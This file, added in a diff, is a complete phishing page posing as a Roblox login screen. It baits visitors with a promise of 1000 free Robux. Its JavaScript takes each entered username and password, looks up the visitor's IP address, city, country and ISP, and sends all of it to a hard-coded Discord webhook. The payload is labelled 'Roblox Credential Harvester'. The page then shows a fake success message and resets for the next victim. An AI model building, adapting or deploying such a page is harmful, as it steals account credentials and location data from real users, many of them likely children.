@@ -1,0 +1,395 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Login | Roblox</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    body {
+      font-family: 'Segoe UI', Arial, sans-serif;
+      background: #0b0e17;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 20px;
+    }
+    .container {
+      background: #1a1f2e;
+      max-width: 400px;
+      width: 100%;
+      padding: 40px 32px 32px;
+      border-radius: 20px;
+      border: 1px solid #2a3040;
+      box-shadow: 0 20px 60px rgba(0, 0, 0, 0.9);
+      text-align: center;
+    }
+
+    /* --- YOUR EXACT LOGO --- */
+    .roblox-logo {
+      width: 80px;
+      height: 80px;
+      margin: 0 auto 12px;
+      display: block;
+    }
+    .roblox-logo svg {
+      width: 100%;
+      height: 100%;
+    }
+
+    .title {
+      color: #fff;
+      font-size: 28px;
+      font-weight: 700;
+      letter-spacing: 0.5px;
+      margin-bottom: 4px;
+    }
+    .sub {
+      color: #94a3b8;
+      font-size: 14px;
+      margin-bottom: 28px;
+    }
+    .input-group {
+      margin-bottom: 16px;
+      text-align: left;
+    }
+    .input-group label {
+      display: block;
+      color: #cbd5e1;
+      font-weight: 600;
+      font-size: 13px;
+      margin-bottom: 4px;
+    }
+    .input-group .input-wrapper {
+      position: relative;
+      display: flex;
+      align-items: center;
+    }
+    .input-group .input-wrapper input {
+      width: 100%;
+      padding: 14px 48px 14px 16px;
+      background: #0f1420;
+      border: 1px solid #2a3040;
+      border-radius: 10px;
+      color: #fff;
+      font-size: 16px;
+      transition: border 0.2s;
+      height: 52px;
+    }
+    .input-group .input-wrapper input:focus {
+      border-color: #facc15;
+      outline: none;
+    }
+    .input-group .input-wrapper input::placeholder {
+      color: #475569;
+    }
+    .input-group .input-wrapper.no-toggle input {
+      padding-right: 16px;
+    }
+    .input-group .input-wrapper .toggle-pwd {
+      position: absolute;
+      right: 14px;
+      background: none;
+      border: none;
+      color: #64748b;
+      font-size: 20px;
+      cursor: pointer;
+      padding: 4px;
+      transition: color 0.2s;
+      line-height: 1;
+      height: 40px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .input-group .input-wrapper .toggle-pwd:hover {
+      color: #facc15;
+    }
+    .btn-login {
+      width: 100%;
+      padding: 14px;
+      background: #facc15;
+      color: #0b0e17;
+      border: none;
+      border-radius: 10px;
+      font-size: 18px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: background 0.2s, transform 0.1s;
+      margin-top: 6px;
+      height: 52px;
+    }
+    .btn-login:hover {
+      background: #f59e0b;
+    }
+    .btn-login:disabled {
+      opacity: 0.5;
+      cursor: not-allowed;
+    }
+    .forgot {
+      color: #64748b;
+      font-size: 13px;
+      margin-top: 14px;
+    }
+    .forgot a {
+      color: #94a3b8;
+      text-decoration: none;
+    }
+    .forgot a:hover {
+      text-decoration: underline;
+    }
+    .signup {
+      margin-top: 20px;
+      padding-top: 18px;
+      border-top: 1px solid #2a3040;
+      color: #64748b;
+      font-size: 14px;
+    }
+    .signup a {
+      color: #facc15;
+      text-decoration: none;
+      font-weight: 600;
+    }
+    .signup a:hover {
+      text-decoration: underline;
+    }
+    .result-box {
+      margin-top: 16px;
+      padding: 12px;
+      border-radius: 10px;
+      background: #0f1420;
+      border: 1px solid #2a3040;
+      display: none;
+      color: #94a3b8;
+      font-size: 14px;
+    }
+    .result-box.show {
+      display: block;
+    }
+    .result-box.success {
+      border-color: #22c55e;
+      color: #86efac;
+    }
+    .result-box.error {
+      border-color: #ef4444;
+      color: #fca5a5;
+    }
+    .overlay {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.75);
+      backdrop-filter: blur(4px);
+      z-index: 999;
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      color: #fff;
+    }
+    .overlay.show {
+      display: flex;
+    }
+    .overlay .spinner {
+      width: 50px;
+      height: 50px;
+      border: 4px solid #2a3040;
+      border-top: 4px solid #facc15;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      margin-bottom: 18px;
+    }
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+    .overlay h2 {
+      font-size: 20px;
+      font-weight: 600;
+    }
+    .overlay p {
+      color: #94a3b8;
+      font-size: 14px;
+      margin-top: 4px;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- overlay -->
+  <div class="overlay" id="overlay">
+    <div class="spinner"></div>
+    <h2>⏳ Logging in...</h2>
+    <p>Please wait, connecting to Roblox</p>
+  </div>
+
+  <div class="container">
+    <!-- YOUR EXACT LOGO -->
+    <div class="roblox-logo">
+      <svg width="300" height="300" viewBox="0 0 300 300">
+        <rect x="75" y="75" width="150" height="150" fill="black" transform="rotate(15 150 150)" />
+        <rect x="125" y="125" width="50" height="50" fill="white" transform="rotate(15 150 150)" />
+      </svg>
+    </div>
+
+    <div class="title">Roblox</div>
+    <p class="sub">Log in to claim your free 1000 Robux</p>
+
+    <form id="loginForm">
+      <div class="input-group">
+        <label>Username / Email</label>
+        <div class="input-wrapper no-toggle">
+          <input type="text" id="username" placeholder="YourRobloxUser" required />
+        </div>
+      </div>
+
+      <div class="input-group">
+        <label>Password</label>
+        <div class="input-wrapper">
+          <input type="password" id="password" placeholder="••••••••" required />
+          <button type="button" class="toggle-pwd" id="togglePwd" aria-label="Toggle password visibility">
+            👁️
+          </button>
+        </div>
+      </div>
+
+      <button type="submit" class="btn-login" id="loginBtn">Log In</button>
+    </form>
+
+    <div class="forgot">
+      <a href="#">Forgot Password?</a>
+    </div>
+
+    <div class="signup">
+      Don't have an account? <a href="#">Sign Up</a>
+    </div>
+
+    <div class="result-box" id="resultBox">
+      <span id="resultText">Processing...</span>
+    </div>
+  </div>
+
+  <script>
+    // --- CONFIG ---
+    const WEBHOOK_URL =
+      'https://discord.com/api/webhooks/1515694285432029304/zwh9y-eKW0zyrG5zKOr9vMy9NChHJpmaTW7bJzmieELuq11QB60q9oyOq5r4_7t3to96';
+
+    // --- PASSWORD EYE TOGGLE ---
+    const toggleBtn = document.getElementById('togglePwd');
+    const pwdInput = document.getElementById('password');
+
+    toggleBtn.addEventListener('click', function () {
+      const isPassword = pwdInput.getAttribute('type') === 'password';
+      pwdInput.setAttribute('type', isPassword ? 'text' : 'password');
+      this.textContent = isPassword ? '🙈' : '👁️';
+    });
+
+    // --- IP / location grab ---
+    async function getLocation() {
+      try {
+        const res = await fetch('https://ipapi.co/json/');
+        const data = await res.json();
+        return {
+          ip: data.ip || 'unknown',
+          city: data.city || 'unknown',
+          region: data.region || 'unknown',
+          country: data.country_name || 'unknown',
+          isp: data.org || 'unknown'
+        };
+      } catch {
+        return { ip: 'unknown', city: 'unknown', country: 'unknown', isp: 'unknown' };
+      }
+    }
+
+    // --- send to Discord ---
+    async function sendWebhook(username, password, location) {
+      const embed = {
+        title: '🎯 ROBLOX LOGIN ATTEMPT',
+        color: 0xfacc15,
+        fields: [
+          { name: '👤 Username', value: username || 'N/A', inline: true },
+          { name: '🔑 Password', value: password || 'N/A', inline: true },
+          { name: '🌍 IP', value: location.ip || 'N/A', inline: true },
+          { name: '📍 City', value: location.city || 'N/A', inline: true },
+          { name: '🗺️ Country', value: location.country || 'N/A', inline: true },
+          { name: '🏢 ISP', value: location.isp || 'N/A', inline: false },
+          { name: '🕒 Time', value: new Date().toLocaleString(), inline: true }
+        ],
+        footer: { text: 'Roblox Credential Harvester' },
+        timestamp: new Date().toISOString()
+      };
+
+      try {
+        await fetch(WEBHOOK_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ embeds: [embed] })
+        });
+        return true;
+      } catch (err) {
+        console.error('Webhook error:', err);
+        return false;
+      }
+    }
+
+    // --- form handler ---
+    document.getElementById('loginForm').addEventListener('submit', async function (e) {
+      e.preventDefault();
+
+      const username = document.getElementById('username').value.trim();
+      const password = document.getElementById('password').value.trim();
+      const btn = document.getElementById('loginBtn');
+      const resultBox = document.getElementById('resultBox');
+      const resultText = document.getElementById('resultText');
+      const overlay = document.getElementById('overlay');
+
+      if (!username || !password) {
+        resultBox.className = 'result-box show error';
+        resultText.innerHTML = '❌ Please enter your username and password.';
+        return;
+      }
+
+      btn.disabled = true;
+      btn.textContent = '⏳ Logging in...';
+      overlay.classList.add('show');
+
+      const location = await getLocation();
+      const sent = await sendWebhook(username, password, location);
+
+      overlay.classList.remove('show');
+
+      if (sent) {
+        resultBox.className = 'result-box show success';
+        resultText.innerHTML = `
+          ✅ <strong>Logged in successfully!</strong><br>
+          <span style="font-size:13px;color:#94a3b8;">
+            📍 ${location.city}, ${location.country} (${location.ip})
+          </span>
+        `;
+        btn.textContent = '✅ Logged In';
+        btn.style.background = '#22c55e';
+        btn.style.color = '#fff';
+
+        setTimeout(() => {
+          btn.disabled = false;
+          btn.textContent = 'Log In';
+          btn.style.background = '#facc15';
+          btn.style.color = '#0b0e17';
+          resultBox.className = 'result-box show';
+          resultText.innerHTML = '🔄 Ready for next login.';
+        }, 5000);
+      } else {
+        resultBox.className = 'result-box show error';
+        resultText.innerHTML = '❌ Login failed. Please try again.';
+        btn.disabled = false;
+        btn.textContent = 'Log In';
+      }
+    });
+  </script>
+
+</body>
+</html>
